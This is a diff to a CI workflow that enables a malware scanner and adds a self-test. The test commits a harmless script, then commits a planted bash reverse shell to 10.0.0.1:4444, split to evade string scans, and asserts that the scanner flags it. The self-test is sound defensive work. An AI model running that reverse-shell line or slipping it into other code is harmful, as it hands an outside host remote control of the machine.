@@ -28,6 +28,7 @@ jobs:
       runs-on: ${{ matrix.runner }}
       dash-exclude-defaults: false
       guarddog: ${{ matrix.guarddog }} # Opt-in for callers, so only the self-test covers the gate.
+      malcontent: true # Opt-in for callers.
       runner-tier: true # Opt-in for callers.
       vet: true # Opt-in for callers. This tree declares two manifests, so the scan is cheap.
 
@@ -166,6 +167,44 @@ jobs:
           printf '%s\n' "$OUTPUT"
           [ "$OUTCOME" = failure ] || { echo "::error::cache policies passed a call with no cache-mode"; exit 1; }
           printf '%s' "$OUTPUT" | grep -q cache-call-unrestricted || { echo "::error::no cache-call-unrestricted finding"; exit 1; }
+
+  malcontent-planted:
+    runs-on: blacksmith-2vcpu-ubuntu-2404
+    timeout-minutes: 5
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+      - id: base
+        run: echo "sha=$(git rev-parse HEAD)" >> "$GITHUB_OUTPUT"
+      - name: Commit a harmless script
+        run: |
+          mkdir -p planted
+          printf '#!/bin/bash\necho hello\n' > planted/hello.sh
+          git add planted
+          git -c user.name=self-test -c user.email=self-test@example.invalid commit -qm harmless
+      - name: Scan the harmless commit
+        uses: ./tools/malcontent
+        with:
+          base-ref: ${{ steps.base.outputs.sha }}
+      - name: Commit a reverse shell
+        run: |
+          # Split so this file stays clean under the fleet scans.
+          printf '#!/bin/bash\nbash -i >& /dev/%s/10.0.0.1/4444 0>&1\n' tcp > planted/shell.sh
+          git add planted
+          git -c user.name=self-test -c user.email=self-test@example.invalid commit -qm planted
+      - id: planted
+        continue-on-error: true
+        uses: ./tools/malcontent
+        with:
+          base-ref: ${{ steps.base.outputs.sha }}
+      - name: Assert the reverse shell fails
+        env:
+          OUTCOME: ${{ steps.planted.outcome }}
+        run: |
+          [ "$OUTCOME" = failure ] || { echo "::error::malcontent passed a planted reverse shell"; exit 1; }
 
   tools:
     runs-on: blacksmith-2vcpu-ubuntu-2404
